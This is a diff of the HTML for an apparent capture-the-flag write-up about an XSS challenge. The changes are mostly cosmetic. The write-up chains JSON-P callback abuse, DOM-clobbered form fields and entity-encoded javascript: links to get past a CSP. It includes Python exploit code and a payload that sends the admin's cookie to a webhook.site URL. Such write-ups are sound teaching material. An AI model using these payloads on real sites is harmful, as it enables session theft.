 </span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">if</span> (<span style="color:#f92672">!</span><span style="color:#a6e22e">post</span>) {
 </span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">res</span>.<span style="color:#a6e22e">status</span>(<span style="color:#ae81ff">404</span>).<span style="color:#a6e22e">render</span>(<span style="color:#e6db74">&#34;error&#34;</span>, { <span style="color:#a6e22e">status</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">404</span>, <span style="color:#a6e22e">message</span><span style="color:#f92672">:</span> <span style="color:#e6db74">&#34;Post not found&#34;</span> });
@@ -384,7 +381,7 @@
 </span></span></code></pre></div><p>Let&rsquo;s take a look a the template.</p>
 <h4 id="postejs">post.ejs<a href="#postejs" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h4>
 <p>The template mostly contains some boiler plate HTML for rendering. The title and date attributes are rendered escaped, while the html of the post will be inserted without escaping.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">style</span>&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">style</span>&gt;
 </span></span><span style="display:flex;"><span>  @<span style="color:#66d9ef">view-transition</span> {
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">navigation</span><span style="color:#f92672">:</span> <span style="color:#f92672">auto</span><span style="color:#f92672">;</span>
 </span></span><span style="display:flex;"><span>  }
@@ -404,7 +401,7 @@
 </span></span><span style="display:flex;"><span>&lt;/<span style="color:#f92672">article</span>&gt;
 </span></span></code></pre></div><h4 id="errorejs">error.ejs<a href="#errorejs" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h4>
 <p>The error page displayed in case of an invalid id features the message and status. Since both values are escaped and hardcoded in the backend, this tempalte has no value for our exploitation attempt.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">style</span>&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">style</span>&gt;
 </span></span><span style="display:flex;"><span>  @<span style="color:#66d9ef">view-transition</span> {
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">navigation</span><span style="color:#f92672">:</span> <span style="color:#f92672">auto</span><span style="color:#f92672">;</span>
 </span></span><span style="display:flex;"><span>  }
@@ -425,18 +422,18 @@
 <p>JSON-P was invented in 2005 for requesting JSON data from foreign origins. For JSON-P, the JSON data is wrapped inside a javascript callback. This allows the requesting website to perform the request via a <code>script</code> tag. In contrast to <code>XMLHttpRequest</code>, <code>script</code> tags are not restricted by the same-origin policy. If the backend want&rsquo;s to restrict the audience to certain origins, it must be implemented manually, for example by evaluating the <code>Origin</code> header.</p>
 <p>Four years later, Cross-Origin Resource Sharing (CORS) was specified. CORS specifies a method for arbitrary cross-origin requests. If the request was not possible before the introduction of CORS, the browser performs a preflight request. This is a request that uses the <code>OPTIONS</code> request method and some <code>Access-Control-Request-*</code> headers with request attributes like method and headers to ask the server for permission. The server answers with a bunch of <code>Access-Control-Allow-*</code> headers that specify the allowed origins, methods, headers and some other restrictions that will be enforced by the browser. The browser only sends the actual request, if all requested attributes were allowed by the server. In case of already possible requests, like GET requests and form POSTs with standard headers, &hellip;, the browser directly sends the request and drops the response, if the server does not include the required <code>Access-Control-Allow</code> headers. Since CORS has a detailed spec and superior possibilites in contrast to JSON-P, there is little to no reason to use JSON-P in modern websites.</p>
 <p>After this introduction to CORS and JSON-P, let&rsquo;s take a closer look at the endpoint. The endpoint allows the user to specify an arbitrary callback function. The name of the callback function is restricted to letters, numbers, underscores and dots. While this allows us calling functions of objects, like <code>foo.bar()</code>, it prohibits more complex chains, like <code>foo.bar(&quot;baz&quot;)</code>. In contrast, Express.js also allows dollars and square brackets ([1])[https://github.com/expressjs/express/blob/v5.3.0/lib/response.js#L290].</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#a6e22e">app</span>.<span style="color:#a6e22e">get</span>(<span style="color:#e6db74">&#34;/jsonp/:id&#34;</span>, (<span style="color:#a6e22e">req</span>, <span style="color:#a6e22e">res</span>) =&gt; {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#a6e22e">app</span>.<span style="color:#a6e22e">get</span>(<span style="color:#e6db74">&#34;/jsonp/:id&#34;</span>, (<span style="color:#a6e22e">req</span>, <span style="color:#a6e22e">res</span>) =&gt; {
 </span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">const</span> <span style="color:#a6e22e">callback</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">req</span>.<span style="color:#a6e22e">query</span>[<span style="color:#a6e22e">app</span>.<span style="color:#a6e22e">get</span>(<span style="color:#e6db74">&#39;jsonp callback name&#39;</span>)];
 </span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">if</span> (<span style="color:#f92672">!</span><span style="color:#a6e22e">callback</span> <span style="color:#f92672">||</span> <span style="color:#f92672">!</span><span style="color:#a6e22e">callback</span>.<span style="color:#a6e22e">match</span>(<span style="color:#e6db74">/^[\w.]+$/</span>)) {
 </span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">res</span>.<span style="color:#a6e22e">status</span>(<span style="color:#ae81ff">400</span>).<span style="color:#a6e22e">render</span>(<span style="color:#e6db74">&#34;error&#34;</span>, { <span style="color:#a6e22e">status</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">400</span>, <span style="color:#a6e22e">message</span><span style="color:#f92672">:</span> <span style="color:#e6db74">&#34;Invalid callback&#34;</span> });
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span>;
 </span></span><span style="display:flex;"><span>  }
 </span></span><span style="display:flex;"><span>  <span style="color:#75715e">// ...
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>});
+</span></span></span><span style="display:flex;"><span>});
 </span></span></code></pre></div><p>The second half of the endpoint just loads the post and dumps it into Express.js&rsquo; <code>jsonp</code> function.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#a6e22e">app</span>.<span style="color:#a6e22e">get</span>(<span style="color:#e6db74">&#34;/jsonp/:id&#34;</span>, (<span style="color:#a6e22e">req</span>, <span style="color:#a6e22e">res</span>) =&gt; {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#a6e22e">app</span>.<span style="color:#a6e22e">get</span>(<span style="color:#e6db74">&#34;/jsonp/:id&#34;</span>, (<span style="color:#a6e22e">req</span>, <span style="color:#a6e22e">res</span>) =&gt; {
 </span></span><span style="display:flex;"><span>  <span style="color:#75715e">// ...
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>  <span style="color:#66d9ef">const</span> <span style="color:#a6e22e">post</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">posts</span>.<span style="color:#a6e22e">get</span>(<span style="color:#a6e22e">req</span>.<span style="color:#a6e22e">params</span>.<span style="color:#a6e22e">id</span>);
+</span></span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">const</span> <span style="color:#a6e22e">post</span> <span style="color:#f92672">=</span> <span style="color:#a6e22e">posts</span>.<span style="color:#a6e22e">get</span>(<span style="color:#a6e22e">req</span>.<span style="color:#a6e22e">params</span>.<span style="color:#a6e22e">id</span>);
 </span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">if</span> (<span style="color:#f92672">!</span><span style="color:#a6e22e">post</span>) {
 </span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">res</span>.<span style="color:#a6e22e">status</span>(<span style="color:#ae81ff">404</span>).<span style="color:#a6e22e">render</span>(<span style="color:#e6db74">&#34;error&#34;</span>, { <span style="color:#a6e22e">status</span><span style="color:#f92672">:</span> <span style="color:#ae81ff">404</span>, <span style="color:#a6e22e">message</span><span style="color:#f92672">:</span> <span style="color:#e6db74">&#34;Post not found&#34;</span> });
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span>;
@@ -444,19 +441,19 @@
 </span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">res</span>.<span style="color:#a6e22e">jsonp</span>(<span style="color:#a6e22e">post</span>);
 </span></span><span style="display:flex;"><span>});
 </span></span></code></pre></div><p>The resulting code generated by Express.js looks like this: Express.js first ensures that the callback is actually a function before calling it with the JSON as it&rsquo;s only parameter. Furthermore, the content type is set to <code>application/json</code></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#75715e">/**/</span> <span style="color:#66d9ef">typeof</span> <span style="color:#a6e22e">myCallback</span> <span style="color:#f92672">===</span> <span style="color:#e6db74">&#39;function&#39;</span> <span style="color:#f92672">&amp;&amp;</span> <span style="color:#a6e22e">myCallback</span>({<span style="color:#e6db74">&#34;title&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;title&#34;</span>,<span style="color:#e6db74">&#34;csp&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;script-src &#39;none&#39;&#34;</span>,<span style="color:#e6db74">&#34;date&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;2026-11-28&#34;</span>,<span style="color:#e6db74">&#34;html&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;&lt;p&gt;Some HTML&lt;/p&gt;&#34;</span>,<span style="color:#e6db74">&#34;id&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;863196a6-63ee-434f-85c3-679a01b8d304&#34;</span>});
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#75715e">/**/</span> <span style="color:#66d9ef">typeof</span> <span style="color:#a6e22e">myCallback</span> <span style="color:#f92672">===</span> <span style="color:#e6db74">&#39;function&#39;</span> <span style="color:#f92672">&amp;&amp;</span> <span style="color:#a6e22e">myCallback</span>({<span style="color:#e6db74">&#34;title&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;title&#34;</span>,<span style="color:#e6db74">&#34;csp&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;script-src &#39;none&#39;&#34;</span>,<span style="color:#e6db74">&#34;date&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;2026-11-28&#34;</span>,<span style="color:#e6db74">&#34;html&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;&lt;p&gt;Some HTML&lt;/p&gt;&#34;</span>,<span style="color:#e6db74">&#34;id&#34;</span><span style="color:#f92672">:</span><span style="color:#e6db74">&#34;863196a6-63ee-434f-85c3-679a01b8d304&#34;</span>});
 </span></span></code></pre></div><h2 id="bot">Bot<a href="#bot" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>After looking at the application, let&rsquo;s take a quick look at the admin bot.</p>
 <p>The bot uses a <a href="https://github.com/JorianWoltjer/rctf/tree/admin-bot-local/apps/admin-bot-cli">generic framework</a> and is configured via a typescript file.</p>
 <p>The relevant part of the file is the following:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span>  <span style="color:#a6e22e">inputs</span><span style="color:#f92672">:</span> {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span>  <span style="color:#a6e22e">inputs</span><span style="color:#f92672">:</span> {
 </span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">url</span><span style="color:#f92672">:</span> {
 </span></span><span style="display:flex;"><span>      <span style="color:#a6e22e">pattern</span><span style="color:#f92672">:</span> <span style="color:#e6db74">&#39;^https?://.*&#39;</span>,
 </span></span><span style="display:flex;"><span>    },
 </span></span><span style="display:flex;"><span>  },
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>  <span style="color:#75715e">// ...
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">ctx</span>.<span style="color:#a6e22e">browserContext</span>.<span style="color:#a6e22e">setCookie</span>({
 </span></span><span style="display:flex;"><span>      <span style="color:#a6e22e">name</span><span style="color:#f92672">:</span> <span style="color:#e6db74">&#39;flag&#39;</span>,
 </span></span><span style="display:flex;"><span>      <span style="color:#a6e22e">value</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">flag</span>,
@@ -482,9 +479,9 @@
 <p>Let&rsquo;s start with the exploit.</p>
 <h2 id="restricted-xss">Restricted XSS<a href="#restricted-xss" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Since only the restriction of the <code>unsafe</code> CSP to admins is enforced in the backend, we can submit posts including <code>script</code> tags and other HTML forbidden in the frontend. Since we are not admin, we have to live with the <code>self</code> CSP option. This restricts us to javascript loaded from the origin of the website. The only route that produces javascript is the JSON-P endpoint.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span> <span style="color:#a6e22e">src</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;http://localhost:3000/jsonp/&lt;uuid&gt;?callback=console.log&#34;</span>&gt;&lt;/<span style="color:#f92672">script</span>&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span> <span style="color:#a6e22e">src</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;http://localhost:3000/jsonp/&lt;uuid&gt;?callback=console.log&#34;</span>&gt;&lt;/<span style="color:#f92672">script</span>&gt;
 </span></span></code></pre></div><p>Fortunately for the fun of this challenge, this is not enough to exfiltrate the cookie, since we somehow have to get the cookie value into some request. Typically, the easiest method is redirecting the page to webhook.site and appending the base64-encoded cookie to the path:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span>window.<span style="color:#a6e22e">location</span>.<span style="color:#a6e22e">href</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;https://webhook.site/7435ee41-18a6-4aa5-a486-4d33092542cb/&#39;</span> <span style="color:#f92672">+</span> <span style="color:#a6e22e">btoa</span>(document.<span style="color:#a6e22e">cookie</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span>window.<span style="color:#a6e22e">location</span>.<span style="color:#a6e22e">href</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;https://webhook.site/7435ee41-18a6-4aa5-a486-4d33092542cb/&#39;</span> <span style="color:#f92672">+</span> <span style="color:#a6e22e">btoa</span>(document.<span style="color:#a6e22e">cookie</span>)
 </span></span></code></pre></div><p>The base64-encoding prevents the request to fail/miss parts of the flag due to special characters.</p>
 <h2 id="escalation">Escalation<a href="#escalation" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>To gain arbitrary javascript execution, we need the <code>unsafe</code> CSP. Since the admin bot can submit posts with this CSP, we have to trick it into submitting our post.</p>
@@ -499,30 +496,30 @@
 <p>Another useful feature of javascript on website increases our attack surface significantly: every HTML element with an <code>id</code> attribute is a global variable with the content of the <code>id</code> attribute as the name.</p>
 <p>Since all form elements inside <code>index.ejs</code> have <code>id</code> attributes, every field is exposed as a global variable. As a result, we for example set the title field via <code>?callback=title.setTextRange</code>. This is possible for nearly all form fields:</p>
 <table>
-<thead>
-<tr>
-<th>field</th>
-<th>method</th>
-<th>resulting value</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>title</td>
-<td><a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLInputElement/setRangeText">setRangeText</a></td>
-<td><code>[object Object]</code></td>
-</tr>
-<tr>
-<td>date</td>
-<td><a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLInputElement/stepUp">stepUp</a></td>
-<td><code>1970-01-01</code></td>
-</tr>
-<tr>
-<td>html</td>
-<td><a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLInputElement/setRangeText">setRangeText</a></td>
-<td><code>[object Object]</code></td>
-</tr>
-</tbody>
+	<thead>
+			<tr>
+					<th>field</th>
+					<th>method</th>
+					<th>resulting value</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>title</td>
+					<td><a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLInputElement/setRangeText">setRangeText</a></td>
+					<td><code>[object Object]</code></td>
+			</tr>
+			<tr>
+					<td>date</td>
+					<td><a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLInputElement/stepUp">stepUp</a></td>
+					<td><code>1970-01-01</code></td>
+			</tr>
+			<tr>
+					<td>html</td>
+					<td><a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLInputElement/setRangeText">setRangeText</a></td>
+					<td><code>[object Object]</code></td>
+			</tr>
+	</tbody>
 </table>
 <p>The value of the combobox can be altered by removing elements via <a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLSelectElement/remove">remove</a>. To get to the <code>unsafe</code> CSP, we just have to remove the first two elements by calling <code>remove</code> twice.</p>
 <p>And finally, the form can be submitted by either submitting the form directly or by clicking the button. While the button does not have an <code>id</code> attribute and is therefore not exposed as a global variable, it can be reached via the other elements and their <code>nextElementSibling</code> property: <code>html.nextElementSibling.click</code>.</p>
@@ -545,11 +542,11 @@
 <p>With all those prerequisites, we can tackle the final challenge: writing some javascript that does not contain the characters <code>Oobject </code>. The banned spaces do not pose a big problem, since every other whitespace, like newline or tab, also work.</p>
 <p>A simple solution would be the usage of <a href="https://jsfuck.com/">JSFuck</a>, a subset of javascript that only uses <code>()[]!+</code>. Unfortunately, this relies on <code>eval</code> for string execution, which is gated behind the <code>unsafe-eval</code> CSP value.</p>
 <p>Luckily, HTML allows escapings inside attributes:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">IFRAME</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">IFRAME</span>
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">SRC</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;JAVASCRIPT:&amp;#99;&amp;#111;ns&amp;#111;l&amp;#101;.l&amp;#111;g(&#39;TEST&#39;)&#34;</span>&gt;&lt;/<span style="color:#f92672">IFRAME</span>&gt;
 </span></span></code></pre></div><p>Unfortunately, iframes are still banned due to the <code>X-Frame-Options: DENY</code> header, which seems to count for the entire site, including this simple javascript iframe. Another possible way for javascript execution would be an event handler. This fails due to our changed regex that forbids lowercase and uppercase <code>o</code>, which is required, since all event handlers are defined by attributes starting with <code>on</code>.</p>
 <p>As a fallback, we can use a link with an <code>id</code> and activate it by calling <code>click</code>. Since <code>click</code> contains a <code>c</code>, we have to access it via square brackets notation instead of dot notation, since it allows us using standard string escapes.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">A</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">A</span>
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">ID</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;xss&#34;</span>
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">HREF</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;JAVASCRIPT:&amp;#99;&amp;#111;ns&amp;#111;l&amp;#101;.l&amp;#111;g(&#39;TEST&#39;)&#34;</span>&gt;TEST&lt;/<span style="color:#f92672">A</span>&gt;
 </span></span><span style="display:flex;"><span>&lt;<span style="color:#f92672">SCRIPT</span>&gt;
@@ -558,7 +555,7 @@
 </span></span></code></pre></div><h1 id="final-exploit">Final exploit<a href="#final-exploit" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h1>
 <p>Now we just have to chain all those concepts and pieces into one exploit.</p>
 <p>First we have to create a post that we can use for the JSON-P endpoint:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> requests
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> requests
 </span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> urllib.parse <span style="color:#f92672">import</span> quote_plus
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>URL <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;https://something-52a6bffd602f.i02.inst.lakechalls.ch/&#39;</span>
@@ -581,7 +578,7 @@
 </span></span><span style="display:flex;"><span>res <span style="color:#f92672">=</span> s<span style="color:#f92672">.</span>get(URL <span style="color:#f92672">+</span> res<span style="color:#f92672">.</span>json()[<span style="color:#e6db74">&#34;url&#34;</span>])
 </span></span><span style="display:flex;"><span>print(res<span style="color:#f92672">.</span>headers[<span style="color:#e6db74">&#34;Content-Security-Policy&#34;</span>])
 </span></span></code></pre></div><p>As next step, we can build the post with the restricted XSS that will fill most of the form and submit it.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># Build a submission with XSS/JSONP Callbacks</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># Build a submission with XSS/JSONP Callbacks</span>
 </span></span><span style="display:flex;"><span>xss_url <span style="color:#f92672">=</span> URL <span style="color:#f92672">+</span> <span style="color:#e6db74">&#34;/jsonp/&#34;</span> <span style="color:#f92672">+</span> id <span style="color:#f92672">+</span> <span style="color:#e6db74">&#34;?callback=&#34;</span>
 </span></span><span style="display:flex;"><span>res <span style="color:#f92672">=</span> s<span style="color:#f92672">.</span>get(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;</span><span style="color:#e6db74">{</span>xss_url<span style="color:#e6db74">}</span><span style="color:#e6db74">alert&#34;</span>)
 </span></span><span style="display:flex;"><span>print(res<span style="color:#f92672">.</span>text)
@@ -603,7 +600,7 @@
 </span></span><span style="display:flex;"><span>print(<span style="color:#e6db74">&#34;XSS Execution on: &#34;</span>)
 </span></span><span style="display:flex;"><span>print(poisoned_submission)
 </span></span></code></pre></div><p>As last step, we have to build our own website that opens the popup, redirects to the fom and fills the html field with our second stage. Since we compute the strings in python, we just escape all characters for simplicity.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>payload <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&#39;</span><span style="color:#f92672">.</span>join(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;&amp;#</span><span style="color:#e6db74">{</span>ord(c)<span style="color:#e6db74">}</span><span style="color:#e6db74">;&#39;</span> <span style="color:#66d9ef">for</span> c <span style="color:#f92672">in</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;javascript:window.location.href=&#39;https://webhook.site/7435ee41-18a6-4aa5-a486-4d33092542cb/&#39;+btoa(document.cookie)&#34;</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>payload <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&#39;</span><span style="color:#f92672">.</span>join(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;&amp;#</span><span style="color:#e6db74">{</span>ord(c)<span style="color:#e6db74">}</span><span style="color:#e6db74">;&#39;</span> <span style="color:#66d9ef">for</span> c <span style="color:#f92672">in</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;javascript:window.location.href=&#39;https://webhook.site/7435ee41-18a6-4aa5-a486-4d33092542cb/&#39;+btoa(document.cookie)&#34;</span>)
 </span></span><span style="display:flex;"><span>click <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&#39;</span><span style="color:#f92672">.</span>join(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;</span><span style="color:#ae81ff">\\</span><span style="color:#e6db74">x</span><span style="color:#e6db74">{</span>ord(c)<span style="color:#e6db74">:</span><span style="color:#e6db74">02x</span><span style="color:#e6db74">}</span><span style="color:#e6db74">&#39;</span> <span style="color:#66d9ef">for</span> c <span style="color:#f92672">in</span> <span style="color:#e6db74">&#39;click&#39;</span>)<span style="color:#f92672">.</span>upper()<span style="color:#f92672">.</span>replace(<span style="color:#e6db74">&#34;X&#34;</span>,<span style="color:#e6db74">&#34;x&#34;</span>)
 </span></span><span style="display:flex;"><span>admin_xss <span style="color:#f92672">=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;&lt;A</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">ID=&#34;xss&#34;</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">HREF=&#34;</span><span style="color:#e6db74">{</span>payload<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;&gt;XSS&lt;/A&gt;&lt;SCRIPT&gt;xss[&#34;</span><span style="color:#e6db74">{</span>click<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;]()&lt;/SCRIPT&gt;&#39;</span>
 </span></span><span style="display:flex;"><span>
@@ -659,7 +656,7 @@
   <div class="footer__inner">
     
       <div class="copyright copyright--user">
-        <span>© 2021-2024 CyberTaskForce Zero</span>
+        <span>© 2021-2024, 2026 CyberTaskForce Zero</span>
     
         <span>:: Theme made by <a href="https://twitter.com/panr">panr</a></span>
       </div>
